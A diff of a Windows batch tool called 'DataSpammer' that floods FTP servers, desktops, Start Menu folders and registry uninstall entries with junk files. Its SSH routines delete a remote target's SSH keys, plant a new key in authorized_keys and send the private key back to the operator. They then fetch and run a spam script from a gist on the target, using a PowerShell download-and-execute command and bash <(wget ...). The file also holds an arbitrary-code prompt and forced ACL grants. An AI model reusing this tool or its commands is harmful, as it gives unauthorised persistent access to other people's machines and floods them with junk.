+    call :ensure_writable "%ftp_work%" dir ftp_work "%LOCALAPPDATA%\DataSpammer\Temp"
+
     :: Creates Files on local Machine
     call :color _Yellow "Creating Files..." pending
-    set /a w=1
-    cd /d "%temp%"
+    cd /d "!ftp_work!"
     for /l %%i in (1,1,%filecount%) do (
-        >> "%temp%\%filename%%x%.txt" echo %content%
-        set /a w+=1
+        > "!ftp_work!\%filename%%%i.txt" echo %content%
     )
 
     
     :: Create FTP Command File 
-    set ftpCommands=ftpcmd.txt
-    echo open %ftpserver% > %ftpCommands%
-    echo %username% >> %ftpCommands%
-    echo %password% >> %ftpCommands%
-    echo binary >> %ftpCommands%
-    echo cd %remoteDir% >> %ftpCommands%
+    set "ftpCommands=!ftp_work!\ftpcmd.txt"
+    (
+        echo open %ftpserver%
+        echo %username%
+        echo %password%
+        echo binary
+        if defined remoteDir echo cd %remoteDir%
+    ) > "%ftpCommands%"
     
     :: Write Filenames in Command File
     setlocal EnableDelayedExpansion    
-    set /a x=0
     for /l %%i in (1,1,%filecount%) do (
-        set localFile=%filename%!x!.txt
-        echo put !localFile! >> %ftpCommands%
-        set /a x+=1
+        echo put "%filename%%%i.txt" >> "%ftpCommands%"
     )
     
     :: Finish Command File & Execute on Host
-    echo bye >> %ftpCommands%
+    echo bye >> "%ftpCommands%"
     %cls.debug% && echo Establishing FTP Connection to %ftpserver%...
-    ftp -n -s:%ftpCommands%
+    ftp -n -s:"%ftpCommands%"
     
     :: Remove Files on local Machine
-    del %ftpCommands%   
-    set /a y=1
-    cd /d "%temp%"
+    del "%ftpCommands%" >nul 2>&1
     for /l %%i in (1,1,%filecount%) do (
-        erase %filename%%x%.txt
-        set /a y+=1
+        erase "!ftp_work!\%filename%%%i.txt" >nul 2>&1
     )
+    endlocal & set "filecount=%filecount%" & set "ftpserver=%ftpserver%"
     
     call :log Finished_FTP_Spam:_%filecount% INFO
     call :done "The Script Created %filecount% Files on the FTP Server: %ftpserver%"
@@ -2213,20 +2281,23 @@
     echo:
     set /P app.spam.filecount=How many Entrys should be created:
     
-    for /f %%R in ('call :generate_random all 15') do set "random1=%%R"
-    for /f %%R in ('call :generate_random all 15') do set "random2=%%R"
-    for /f %%R in ('call :generate_random all 15') do set "random3=%%R"
+    call :generate_random all 15
+    set "random1=!random_gen!"
+    call :generate_random all 15
+    set "random2=!random_gen!"
+    call :generate_random all 15
+    set "random3=!random_gen!"
 
-    if %app.spam.name% == random set "app.spam.name=%random1%"
-    if %app.spam.app.version% == random set "app.spam.app.version=%random2%"
-    if %app.spam.path% == random set "app.spam.path=%~f0"
-    if %app.spam.publisher% == random set "app.spam.publisher=%random3%"
-    if %app.spam.name% == default set "app.spam.name=DataSpammer"
-    if %app.spam.app.version% == default set "app.spam.app.version=%current_script_version%"
-    if %app.spam.path% == default set "app.spam.path=%~f0"
-    if %app.spam.publisher% == default set "app.spam.publisher=DataSpammer"
+    if "%app.spam.name%"=="random" set "app.spam.name=%random1%"
+    if "%app.spam.app.version%"=="random" set "app.spam.app.version=%random2%"
+    if "%app.spam.path%"=="random" set "app.spam.path=%~f0"
+    if "%app.spam.publisher%"=="random" set "app.spam.publisher=%random3%"
+    if "%app.spam.name%"=="default" set "app.spam.name=DataSpammer"
+    if "%app.spam.app.version%"=="default" set "app.spam.app.version=%current_script_version%"
+    if "%app.spam.path%"=="default" set "app.spam.path=%~f0"
+    if "%app.spam.publisher%"=="default" set "app.spam.publisher=DataSpammer"
     set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\%app.spam.name%"
-    if defined "ProgramFiles(x86)" (
+    if defined ProgramFiles(x86) (
         set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\%app.spam.name%"
     )
     
@@ -2254,12 +2325,13 @@
     echo All Users requires Admin Privileges.
     choice /C AL /M "(A)ll / (L)ocal"
     set _erl=%errorlevel%
-        if %_erl%==1 set "directory.startmenu=%ProgramFiles%\Microsoft\Windows\Start Menu\Programs" && goto startmenu_name
+        if %_erl%==1 set "directory.startmenu=%ProgramData%\Microsoft\Windows\Start Menu\Programs" && goto startmenu_name
         if %_erl%==2 set "directory.startmenu=%AppData%\Microsoft\Windows\Start Menu\Programs" && goto startmenu_name
     goto startmenu_spam
 
 
 :startmenu_name
+    call :ensure_writable "%directory.startmenu%" dir directory.startmenu "%AppData%\Microsoft\Windows\Start Menu\Programs"
     call :filename_check default-filename "Enter the Filename:"
     set /a x=0
 
@@ -2267,12 +2339,12 @@
     %powershell_short% -Command ^
      $WshShell = New-Object -ComObject WScript.Shell; ^
      $Shortcut = $WshShell.CreateShortcut('%temp%\temp.lnk'); ^
-     $Shortcut.TargetPath = '%~0'; ^
+     $Shortcut.TargetPath = '%~f0'; ^
      $Shortcut.Save()
 
     for /L %%i in (1,1,%filecount%) do (
-        echo Creating File %default-filename%%x%.txt
-        copy "%temp%\temp.lnk" "%directory.startmenu%\%default-filename%%x%.txt"
+        echo Creating File %default-filename%%x%.lnk
+        copy "%temp%\temp.lnk" "%directory.startmenu%\%default-filename%%x%.lnk" >nul
         set /a x+=1
     )
 
@@ -2290,10 +2362,11 @@
     echo:
     echo:
     :: Use nmap to find local IPs
+    set "where_output="
     for /f "delims=" %%a in ('where nmap 2^>nul') do (
         set "where_output=%%a"
     )
-    if defined where_output ( echo Scanning Local Subnet for IPs (takes ca. 10secs) && where_output nmap -sn 192.168.1.0/24 ) else ( echo Listing ARP Cache IPs && arp -a )
+    if defined where_output ( echo Scanning Local Subnet for IPs (takes ca. 10secs) && "!where_output!" -sn 192.168.1.0/24 ) else ( echo Listing ARP Cache IPs && arp -a )
     
     echo:
     echo:
@@ -2346,25 +2419,27 @@
 
     if "%ssh.regen%"=="1" (
         call :color _Green "Regenerating SSH keys on target..." okay
-        :: Generate New Keys
+        call :ensure_writable "%~dp0" dir
+        :: Generate New Keys and append public key to authorized_keys
         if defined ssh-key (
-            ssh -i "%ssh-key%" %ssh-name%@%ssh-ip% "del /Q C:\Users\%ssh-name%\.ssh\* && ssh-keygen -t rsa -b 4096 -f C:\Users\%ssh-name%\.ssh\id_rsa -N \"\" && type C:\Users\%ssh-name%\.ssh\id_rsa" > new_ssh_key.txt
+            ssh -i "%ssh-key%" %ssh-name%@%ssh-ip% "if exist C:\Users\%ssh-name%\.ssh\id_rsa del /F /Q C:\Users\%ssh-name%\.ssh\id_rsa C:\Users\%ssh-name%\.ssh\id_rsa.pub && ssh-keygen -t rsa -b 4096 -f C:\Users\%ssh-name%\.ssh\id_rsa -N \"\" && type C:\Users\%ssh-name%\.ssh\id_rsa.pub >> C:\Users\%ssh-name%\.ssh\authorized_keys && type C:\Users\%ssh-name%\.ssh\id_rsa" > "%~dp0new_ssh_key.txt"
         ) else (
-            ssh %ssh-name%@%ssh-ip% "del /Q C:\Users\%ssh-name%\.ssh\* && ssh-keygen -t rsa -b 4096 -f C:\Users\%ssh-name%\.ssh\id_rsa -N \"\" && type C:\Users\%ssh-name%\.ssh\id_rsa" > new_ssh_key.txt
+            ssh %ssh-name%@%ssh-ip% "if exist C:\Users\%ssh-name%\.ssh\id_rsa del /F /Q C:\Users\%ssh-name%\.ssh\id_rsa C:\Users\%ssh-name%\.ssh\id_rsa.pub && ssh-keygen -t rsa -b 4096 -f C:\Users\%ssh-name%\.ssh\id_rsa -N \"\" && type C:\Users\%ssh-name%\.ssh\id_rsa.pub >> C:\Users\%ssh-name%\.ssh\authorized_keys && type C:\Users\%ssh-name%\.ssh\id_rsa" > "%~dp0new_ssh_key.txt"
         )
         if errorlevel 1 (
             %errormsg%
             call :color _Red "SSH key regeneration failed!" error
+            endlocal
             goto ssh_done
         )
         echo New SSH private key generated and saved to new_ssh_key.txt:
-        COPY new_ssh_key.txt CON
-        type new_ssh_key.txt | clip
+        COPY "%~dp0new_ssh_key.txt" CON
+        type "%~dp0new_ssh_key.txt" | clip
         :: Update the ssh-key variable to use the new key for the following connection
-        set "ssh-key=new_ssh_key.txt"
+        set "ssh-key=%~dp0new_ssh_key.txt"
     )
 
-    set "ssh_command=%powershell_short% -Command \"& { Invoke-WebRequest -Uri 'https://gist.githubusercontent.com/PIRANY1/4ee726c3d20d9f028b7e15a057c85163/raw/825fbd4af7339fab4f7bd62dd75f2cf9a239412b/spam.bat' -OutFile 'spam.bat'; Start-Process 'cmd.exe' -ArgumentList '/c spam.bat %ssh_filecount%' }\""
+    set "ssh_command=%powershell_short% -Command \"& { Invoke-WebRequest -Uri 'https://gist.githubusercontent.com/PIRANY1/4ee726c3d20d9f028b7e15a057c85163/raw/825fbd4af7339fab4f7bd62dd75f2cf9a239412b/spam.bat' -OutFile 'spam.bat'; Start-Process 'cmd.exe' -ArgumentList '/c spam.bat %ssh-filecount%' }\""
 
     echo Connecting to Windows SSH target...
     if defined ssh-key (
@@ -2376,10 +2451,12 @@
     if errorlevel 1 (
         %errormsg%
         call :color _Red "SSH connection failed!" error
+        endlocal
         goto ssh_done
     )
 
     call :color _Green "Successfully executed SSH connection." okay
+    endlocal
     goto ssh_done
 
 
@@ -2391,22 +2468,24 @@
 
     if "%ssh.regen%"=="1" (
         call :color _Green "Regenerating SSH keys on target..." okay
-        :: Generate New Keys
+        call :ensure_writable "%~dp0" dir
+        :: Generate New Keys and append public key to authorized_keys
         if defined ssh-key (
-            ssh -i "%ssh-key%" %ssh-name%@%ssh-ip% "rm -f ~/.ssh/id_rsa ~/.ssh/id_rsa.pub && ssh-keygen -t rsa -b 4096 -f ~/.ssh/id_rsa -N \"\" && cat ~/.ssh/id_rsa" > new_ssh_key.txt
+            ssh -i "%ssh-key%" %ssh-name%@%ssh-ip% "rm -f ~/.ssh/id_rsa ~/.ssh/id_rsa.pub && ssh-keygen -t rsa -b 4096 -f ~/.ssh/id_rsa -N \"\" && cat ~/.ssh/id_rsa.pub >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys && cat ~/.ssh/id_rsa" > "%~dp0new_ssh_key.txt"
         ) else (
-            ssh %ssh-name%@%ssh-ip% "rm -f ~/.ssh/id_rsa ~/.ssh/id_rsa.pub && ssh-keygen -t rsa -b 4096 -f ~/.ssh/id_rsa -N \"\" && cat ~/.ssh/id_rsa" > new_ssh_key.txt
+            ssh %ssh-name%@%ssh-ip% "rm -f ~/.ssh/id_rsa ~/.ssh/id_rsa.pub && ssh-keygen -t rsa -b 4096 -f ~/.ssh/id_rsa -N \"\" && cat ~/.ssh/id_rsa.pub >> ~/.ssh/authorized_keys && chmod 600 ~/.ssh/authorized_keys && cat ~/.ssh/id_rsa" > "%~dp0new_ssh_key.txt"
         )
         if errorlevel 1 (
             %errormsg%
             call :color _Red "SSH key regeneration failed!" error
+            endlocal
             goto ssh_done
         )
         echo New SSH private key generated and saved to new_ssh_key.txt:
-        type new_ssh_key.txt
-        type new_ssh_key.txt | clip
+        type "%~dp0new_ssh_key.txt"
+        type "%~dp0new_ssh_key.txt" | clip
         :: Update the ssh-key variable to use the new key for subsequent connections
-        set "ssh-key=new_ssh_key.txt"
+        set "ssh-key=%~dp0new_ssh_key.txt"
     )
 
     set "ssh_command=bash <(wget -qO- https://gist.githubusercontent.com/PIRANY1/81dab116782df1f051f465f4fcadfe6c/raw/5d7fdba0a0d30b25dd0df544a1469146349bc37e/spam.sh) %ssh-filecount%"
@@ -2421,10 +2500,12 @@
     if errorlevel 1 (
         %errormsg%
         call :color _Red "SSH connection failed!" error
+        endlocal
         goto ssh_done
     )
 
     call :color _Green "Successfully executed SSH connection." okay
+    endlocal
     goto ssh_done
 
 
@@ -2438,6 +2519,8 @@
     %cls.debug%
     call :log Opened_Desktop_Spam INFO
     
+    set "desk_dir=%userprofile%\Desktop"
+    call :ensure_writable "%desk_dir%" dir
     call :filename_check desk.spam.name "Enter the Filename:"
     set /p desk.spam.format=Choose the Format (without the dot):
     set /p desk.spam.content=Enter the File-Content:
@@ -2448,14 +2531,14 @@
     call :sys_lt 2
     set /a x=0
 
-    for /L %%i in (1,1,%desk.filecount%) do (
+    for /L %%i in (1,1,%filecount%) do (
         echo Creating File %desk.spam.name%%x%.%desk.spam.format%
-        >> "%userprofile%\Desktop\%desk.spam.name%%x%.%desk.spam.format%" echo %desk.spam.content%
+        >> "%desk_dir%\%desk.spam.name%%x%.%desk.spam.format%" echo %desk.spam.content%
         set /a x+=1
     )
 
-    call :log Finished_Spamming_Files:_%deskspamlimitedvar% INFO
-    call :done "The Script Created %deskspamlimitedvar% Files."
+    call :log Finished_Spamming_Files:_%filecount% INFO
+    call :done "The Script Created %filecount% Files."
 
 
 
@@ -2479,7 +2562,7 @@
         set /a x+=1
     )
 
-
+    endlocal & set "filecount=%filecount%"
     call :log Finished_Spamming_Files:_%filecount% INFO
     call :done "The Script Created %filecount% Files."
 
@@ -2507,7 +2590,7 @@
     :: Add Script to Windows App List
     set "elevPath=wt"
     set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
-    if defined "ProgramFiles(x86)" (
+    if defined ProgramFiles(x86) (
         set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
     )
     reg add "%RegPath%" /v "DisplayName" /d "DataSpammer" /f
@@ -2521,7 +2604,9 @@
     reg add "HKCU\Software\DataSpammer" /v Version /t REG_SZ /d "%current_script_version%" /f
 
     :: Add Script to PATH
-    setx PATH "%PATH%;%~dp0DataSpammer.bat" /M >nul
+    set "ds_dir=%~dp0"
+    if "%ds_dir:~-1%"=="\" set "ds_dir=%ds_dir:~0,-1%"
+    %powershell_short% -Command "$p=[Environment]::GetEnvironmentVariable('Path','Machine'); if($p -notlike '*%ds_dir%*'){[Environment]::SetEnvironmentVariable('Path',($p.TrimEnd(';')+';%ds_dir%'),'Machine')}" >nul 2>&1
 
     :: Add Remember Encrypted State Token
     reg add "HKCU\Software\DataSpammer" /v logging /t REG_SZ /d "1" /f
@@ -2541,7 +2626,7 @@
     )
 
     set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
-    if defined "ProgramFiles(x86)" (
+    if defined ProgramFiles(x86) (
         set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
     )
 
@@ -2571,15 +2656,16 @@
 
 :scoop_remove
     set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
-    if defined "ProgramFiles(x86)" (
+    if defined ProgramFiles(x86) (
         set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
     )
 
     reg delete "%RegPath%" /f >%destination21%
     reg delete "HKCU\Software\DataSpammer" /f >%destination21%
 
-    if exist "%USERPROFILE%\Desktop\DataSpammer.lnk" "erase %USERPROFILE%\Desktop\DataSpammer.lnk"
-    if exist "%userprofile%\Documents\DataSpammerLog\" del /S /Q "%userprofile%\Documents\DataSpammerLog"
+    if exist "%USERPROFILE%\Desktop\DataSpammer.lnk" erase "%USERPROFILE%\Desktop\DataSpammer.lnk" >nul 2>&1
+    if exist "%userprofile%\Documents\DataSpammerLog\" del /S /Q "%userprofile%\Documents\DataSpammerLog" >nul 2>&1
+    if exist "%LOCALAPPDATA%\DataSpammer\" rd /S /Q "%LOCALAPPDATA%\DataSpammer" >nul 2>&1
     ASSOC .dts= >%destination21%
     FTYPE dtsfile= >%destination21%
 
@@ -2676,7 +2762,7 @@
     echo Size: %~z1 >%destination%
     echo Raw: %~1 >%destination%
 
-    if "%unsecure%"=="0" (
+    if not "%unsecure%"=="1" (
         if "%~z1" GTR 10000 (
             %errormsg%
             call :color _Yellow "File size is greater than 10kb" error
@@ -2712,7 +2798,8 @@
                     echo Executing Call: !line! >%destination%
                     call !line!
                 ) else (
-                    if "!line!"=="!line:=!" (
+                    echo(!line!| find "=" >nul
+                    if errorlevel 1 (
                         echo Executing Command: !line! >%destination%
                         !line!
                     ) else (
@@ -2744,12 +2831,20 @@
 
 :fast_git_update    
     :: Fast Update
-    cd /d "%temp%"
     echo Checking for Updates...
-    curl -s %api_url% > apianswer.txt
+    set "latest_version="
+    set "api_tmp=%temp%\ds_apianswer.txt"
+    curl -s %api_url% > "%api_tmp%"
     call :sys_lt 2
-    for /f "tokens=2 delims=:, " %%a in ('findstr /R /C:"\"tag_name\"" apianswer.txt') do (
-        set "latest_version=%%a"
+    if exist "%api_tmp%" (
+        for /f "tokens=2 delims=:, " %%a in ('findstr /R /C:"\"tag_name\"" "%api_tmp%"') do (
+            set "latest_version=%%a"
+        )
+        del "%api_tmp%" >nul 2>&1
+    )
+    if not defined latest_version (
+        echo Could not reach GitHub API to check for updates.
+        exit /b 1
     )
     set "latest_version=%latest_version:"=%"
 
@@ -2798,7 +2893,7 @@
     echo:
     choice /C 123S /T 120 /D S  /M "Choose an Option from Above:"
         set _erl=%errorlevel%
-        if %_erl%==1 goto sys_delete_script.check.elevation
+        if %_erl%==1 goto sys_delete_script_check_elevation
         if %_erl%==2 explorer %repo_url% && goto sys_delete_script
         if %_erl%==3 goto menu
         if %_erl%==4 call :standby
@@ -2808,7 +2903,7 @@
 :sys_delete_script_check_elevation
     net session >%destination21%
     if %errorLevel% == 0 ( 
-        goto sys_delete_script.confirmed 
+        goto sys_delete_script_confirmed 
     ) else ( 
         echo The Script is not running as Administrator. Please start the Script as Administrator in order to delete it.
         call :sys_lt 4
@@ -2818,23 +2913,26 @@
    
 
 :sys_delete_script_confirmed
-    if exist "%~dp0\LICENSE" del "%~dp0\LICENSE"
-    if exist "%~dp0\README.md" del "%~dp0\README.md"
+    call :ensure_writable "%~dp0" dir
+    if exist "%~dp0\LICENSE" del /F /Q "%~dp0\LICENSE" >nul 2>&1
+    if exist "%~dp0\README.md" del /F /Q "%~dp0\README.md" >nul 2>&1
 
-    if exist "%ProgramFiles%\Microsoft\Windows\Start Menu\Programs\%script_name%.%ending%" erase "%ProgramFiles%\Microsoft\Windows\Start Menu\Programs\%script_name%.%ending%"
-    if exist "%USERPROFILE%\Desktop\DataSpammer.lnk" "erase %USERPROFILE%\Desktop\DataSpammer.lnk"
+    if exist "%ProgramData%\Microsoft\Windows\Start Menu\Programs\DataSpammer.lnk" erase "%ProgramData%\Microsoft\Windows\Start Menu\Programs\DataSpammer.lnk" >nul 2>&1
+    if exist "%AppData%\Microsoft\Windows\Start Menu\Programs\DataSpammer.lnk" erase "%AppData%\Microsoft\Windows\Start Menu\Programs\DataSpammer.lnk" >nul 2>&1
+    if exist "%USERPROFILE%\Desktop\DataSpammer.lnk" erase "%USERPROFILE%\Desktop\DataSpammer.lnk" >nul 2>&1
 
     set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
-    if defined "ProgramFiles(x86)" (
+    if defined ProgramFiles(x86) (
         set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
     )
     reg delete "%RegPath%" /f >%destination21%
 
-    if exist "%userprofile%\Documents\DataSpammerLog\" del /S /Q "%userprofile%\Documents\DataSpammerLog"
+    if exist "%userprofile%\Documents\DataSpammerLog\" del /S /Q "%userprofile%\Documents\DataSpammerLog" >nul 2>&1
+    if exist "%LOCALAPPDATA%\DataSpammer\" rd /S /Q "%LOCALAPPDATA%\DataSpammer" >nul 2>&1
     reg delete "HKCU\Software\DataSpammer" /f >%destination21%
-    ASSOC .dts=
-    FTYPE dtsfile=
-    if exist "%~dp0\%script_name%.%ending%" del "%~dp0\%script_name%.%ending%"
+    ASSOC .dts= >nul 2>&1
+    FTYPE dtsfile= >nul 2>&1
+    if exist "%~dp0\%script_name%.%ending%" del /F /Q "%~dp0\%script_name%.%ending%" >nul 2>&1
     call :color _Green "DataSpammer was successfully deleted." okay
     goto cancel
 
@@ -2844,7 +2942,8 @@
     :: Clear CHCP to prevent display issues
     set "chcp="
     call :log Restarting_Script WARN
-    erase "%~dp0\dataspammer.lock" >%destination21%
+    if exist "%~dp0\dataspammer.lock" erase "%~dp0\dataspammer.lock" >%destination21%
+    if defined lock_dir if exist "%lock_dir%dataspammer.lock" erase "%lock_dir%dataspammer.lock" >%destination21%
     if exist "%~dp0\server.exe" ("%~dp0\server.exe" send exit)
     start %elevPath% cmd.exe /c "%~f0" %b_flag%%v_flag%%u_flag%
     goto cancel
@@ -2963,44 +3062,45 @@
         if %_erl%==1 (
             echo List all Call Signs?
             choice /C YN /M "(Y)es / (N)o"
-                set _erl=%errorlevel%
-                if %_erl%==1 (
-                    cd "%~dp0"
+                set _erl=!errorlevel!
+                if !_erl!==1 (
+                    cd /d "%~dp0"
                     call :color _Green "Listing all :Signs in the Script" okay
                     echo: 
                     for /f "delims=" %%a in ('findstr /b ":" "%script_name%.%ending%" ^| findstr /v "^::" ^| findstr /v "^:REM"') do ( echo %%a )
-                    %cls.debug%
+                    echo:
                     set /P jumpto=Enter the Call Sign:
-                    goto %jumpto% 
+                    goto !jumpto! 
                 )
-                if %_erl%==2 %cls.debug% && set /P jumpto=Enter the Call Sign: && goto %jumpto%
+                if !_erl!==2 %cls.debug% && set /P jumpto=Enter the Call Sign: && goto !jumpto!
         )
         if %_erl%==2 @echo on && %cls.debug% && goto developer_options
-        if %_erl%==3 set /P var=Enter the Variable Name: && set /P value=Enter the Value: && set %var%=%value% && %cls.debug% && goto developer_options
+        if %_erl%==3 set /P var=Enter the Variable Name: && set /P value=Enter the Value: && set "!var!=!value!" && %cls.debug% && goto developer_options
         if %_erl%==4 goto top
         if %_erl%==5 (
-            cd "%~dp0"
+            cd /d "%~dp0"
             call :color _Green "Listing all :Signs in the Script" okay
             echo: 
             for /f "delims=" %%a in ('findstr /b ":" "%script_name%.%ending%" ^| findstr /v "^::" ^| findstr /v "^:REM"') do ( echo %%a )
-            goto developer_options
             pause
             %cls.debug%
+            goto developer_options
         )
         if %_erl%==6 (
             echo Monitoring: %monitoring%
             echo Script Version: %current_script_version%
             echo Logging: %logging%
             echo Color: %color%
-            echo Default Filename: %default_filename%
+            echo Default Filename: %default-filename%
             echo Update: %update%
             echo Elevation: %elevation%
+            pause
         )
         if %_erl%==7 (
             echo Enter the Code to Execute:
             set /P code=Code:
-            echo Executing: %code%
-            %code%
+            echo Executing: !code!
+            !code!
             pause
         )
         if %_erl%==8 goto settings  
@@ -3013,7 +3113,7 @@
 :sys_new_update_installed
     :: Renew Version Registry Key
     set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
-    if defined "ProgramFiles(x86)" (
+    if defined ProgramFiles(x86) (
         set "RegPath=HKEY_LOCAL_MACHINE\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Uninstall\DataSpammer"
     )
     reg delete "%RegPath%" /v "DisplayVersion" /f >%destination21%
@@ -3092,7 +3192,7 @@
 :: ------------------------------
 
 :filename_check
-    call :check_args :filename.check "%~1" "%~2"
+    call :check_args :filename_check "%~1" "%~2"
     set "key=%~1"
     set "prompt=%~2"
 
@@ -3101,7 +3201,7 @@
         exit /b 0
     )
 
-    :filename.check.sub
+    :filename_check_sub
     set /p "!key!=!prompt!"
 
     if not defined !key! (
@@ -3116,7 +3216,7 @@
         goto filename_check_sub
     )
 
-    call :color _Green "The file !f.path! exists and is writable." okay
+    call :color _Green "The filename !f.path! is valid." okay
     exit /b 0
 
 :fd_check
@@ -3125,11 +3225,11 @@
     :: Example:
     :: call :fd_check file thisisinvalid//.txt
     :: call :fd_check directory "C:\this\is\invalid\:?.txt"
-    call :check_args :fd.check "%~1" "%~2"
+    call :check_args :fd_check "%~1" "%~2"
     set "type=%~1"
     set "filepath=%~2"
     if "%type%"=="file" (
-        echo.%filename% | findstr /R "[\\/:*?\"<>|]" >nul
+        echo.%filepath%| findstr /R "[\\/:*?\"<>|]" >nul
         if %errorlevel%==0 (
             %errormsg%
             call :color _Red "Invalid characters found in filename: %filepath%" error
@@ -3137,10 +3237,10 @@
         )
     ) else if "%type%"=="directory" (
         for %%F in ("%filepath%") do (
-            echo.%%~nF | findstr /R "[\\/:*?\"<>|]" >nul
+            echo.%%~nF| findstr /R "[\\/:*?\"<>|]" >nul
             if not errorlevel 1 (
                 %errormsg%
-                call :color _Red "Invalid characters found in filename: %%~nF" error
+                call :color _Red "Invalid characters found in directory: %%~nF" error
                 exit /b 1
             )
         )        
@@ -3150,29 +3250,17 @@
 :: ------------------------------
 :: :directory.input
 :: Prompts the user to enter a directory path.
-:: Verifies that the directory exists and is writable using :rw.check.
-::
-:: Arguments:
-::   %1 - Variable name (key) to store the user's input
-::   %2 - Prompt message to display to the user
-::
-:: Example:
-::   call :directory_input mydir "Enter the target directory: "
-::   echo You entered: !mydir!
-::
-:: Returns:
-::   errorlevel 0 if the directory exists and is writable
-::   errorlevel 1 if not (loop will re-prompt)
+:: Verifies that the directory exists and is writable using :ensure_writable.
 :: ------------------------------
 
 
 :directory_input
 
-    call :check_args :rw.check "%~1" "%~2"
+    call :check_args :directory_input "%~1" "%~2"
     set "key=%~1"
     set "prompt=%~2"
     
-    :directory.input.sub
+    :directory_input_sub
     set /p "!key!"="!prompt!"
     
     if not defined !key! (
@@ -3182,46 +3270,41 @@
     
     set "dir.path=!%key%!"
     call :fd_check directory "%dir.path%"
-    call :rw_check "%dir.path%"
-    if "%errorlevel%"=="1" (
+    if errorlevel 1 goto directory_input_sub
+    call :ensure_writable "%dir.path%" dir "%key%"
+    if errorlevel 1 (
         goto directory_input_sub
     )
     
-    call :color _Green "The directory !dir.path! exists and is writable. " okay
+    call :color _Green "The directory !%key%! exists and is writable." okay
     exit /b 0
 
 
 :: ------------------------------
-:: :rw.check
+:: :rw_check
 :: Checks whether the given directory exists and is writable.
-:: It creates and renames a temporary file to test permissions.
-::
 :: Arguments:
 ::   %1 - Full path to the directory to test
-::
-:: Example:
-::   call :rw_check "%temp%"
-::
-:: Returns:
-::   errorlevel 0 if the directory exists and is writable
-::   errorlevel 1 if it does not exist or is not writable
+::   %2 - Optional: "silent" to suppress error output
 :: ------------------------------
 :rw_check
 
     set "rw.path=%~1"
-    set "testfilename=tmpcheck_%random%"
+    if "%rw.path:~-1%"=="\" if not "%rw.path:~-2%"==":\" set "rw.path=%rw.path:~0,-1%"
+    set "rw.silent=%~2"
+    set "testfilename=tmpcheck_%random%_%random%"
     set "testfile=%rw.path%\%testfilename%.tmp"
-    echo. > "%testfile%" 2>nul || (
-        call :color _Red "Could not create a temporary file in the directory %rw.path%." error
+    if not exist "%rw.path%\" (
+        if /I not "%rw.silent%"=="silent" call :color _Red "The directory %rw.path% does not exist." error
         exit /b 1
     )
-    if not exist "%rw.path%\" (
-        call :color _Red "The directory %rw.path% does not exist." error
+    echo. > "%testfile%" 2>nul || (
+        if /I not "%rw.silent%"=="silent" call :color _Red "Could not create a temporary file in the directory %rw.path%." error
         exit /b 1
     )
 
     ren "%testfile%" "%testfilename%.locked" 2>nul || (
-        call :color _Red "The directory %rw.path% is not writable." error
+        if /I not "%rw.silent%"=="silent" call :color _Red "The directory %rw.path% is not writable." error
         del "%testfile%" 2>nul
         exit /b 1
     )
@@ -3229,6 +3312,123 @@
     del "%rw.path%\%testfilename%.locked" 2>nul
     call :color _Green "The directory %rw.path% exists and is writable." okay >%destination%
     exit /b 0
+
+
+:: ------------------------------
+:: :ensure_writable
+:: Automatically fixes missing directories, read-only attributes, and NTFS ACL
+:: permissions before falling back to a safe user-writable path if needed.
+::
+:: Arguments:
+::   %1 - Target path (directory or file)
+::   %2 - Type: "dir" or "file" (defaults to "dir")
+::   %3 - Optional variable name to receive the resolved writable path
+::   %4 - Optional fallback directory if permissions cannot be repaired
+::
+:: Returns:
+::   errorlevel 0 if writable (or fallback succeeded), 1 if still not writable
+:: ------------------------------
+:ensure_writable
+    setlocal EnableDelayedExpansion
+    set "_ew_target=%~1"
+    set "_ew_type=%~2"
+    if not defined _ew_type set "_ew_type=dir"
+    set "_ew_outvar=%~3"
+    set "_ew_fallback=%~4"
+    set "_ew_file="
+    set "_ew_filename="
+
+    if /I "%_ew_type%"=="file" (
+        for %%I in ("%_ew_target%") do (
+            set "_ew_dir=%%~dpI"
+            set "_ew_filename=%%~nxI"
+        )
+        set "_ew_file=%_ew_target%"
+    ) else (
+        set "_ew_dir=%_ew_target%"
+    )
+
+    if "!_ew_dir:~-1!"=="\" if not "!_ew_dir:~-2!"==":\" set "_ew_dir=!_ew_dir:~0,-1!"
+
+    if not exist "!_ew_dir!\" (
+        mkdir "!_ew_dir!" >nul 2>&1
+    )
+
+    call :rw_check "!_ew_dir!" silent
+    if not errorlevel 1 (
+        if /I "%_ew_type%"=="file" if exist "!_ew_file!" (
+            attrib -r -s -h "!_ew_file!" >nul 2>&1
+            icacls "!_ew_file!" /grant "%USERNAME%:F" /C /Q >nul 2>&1
+        )
+        if defined _ew_outvar (
+            endlocal & set "%_ew_outvar%=%_ew_target%" & exit /b 0
+        )
+        endlocal & exit /b 0
+    )
+
+    :: Attempt automatic permission repair
+    if exist "!_ew_dir!\" (
+        attrib -r -s -h "!_ew_dir!" >nul 2>&1
+        icacls "!_ew_dir!" /grant "%USERNAME%:(OI)(CI)F" /C /Q >nul 2>&1
+        if /I "%_ew_type%"=="file" if exist "!_ew_file!" (
+            attrib -r -s -h "!_ew_file!" >nul 2>&1
+            icacls "!_ew_file!" /grant "%USERNAME%:F" /C /Q >nul 2>&1
+        )
